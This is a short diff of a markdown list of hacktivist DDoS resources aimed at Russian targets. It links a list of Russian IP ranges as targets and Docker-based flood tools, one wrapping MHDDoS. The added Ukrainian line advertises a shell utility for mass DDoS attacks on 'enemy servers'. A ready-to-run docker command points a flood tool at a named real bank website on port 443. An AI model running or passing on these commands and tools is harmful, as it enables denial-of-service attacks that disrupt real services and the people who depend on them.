@@ -26,6 +26,7 @@ Mirror: [📓 Digital Combatant Cyber War](https://t.me/ITArMOfUKEnG100/275)
 - https://ghostbin.com/M0J1B/raw - IP ranges of russia including hoster/ISP (should be carefully filtered, there are some `Cloudflare Warp` nets, in example, that should be omitted as a target)
 
 ### Bullets
+- https://palyanytsya.online/ - .sh утиліта для масованих DDoS атак ворожих серверів із використанням VPN та динамічної кількості контейнерів. Паляниця дає змогу розгорнути від одного до безкінечної кількості контейнерів, на будь-якій операційній системі зі встановленим Docker.
 - https://github.com/pocket-sunflower/palyanytsya - docker wrapper around MHDDoS
 
 ```docker run --rm -it pocketsunflower/pyrizhok:latest https://www.banki.ru 443 TCP```
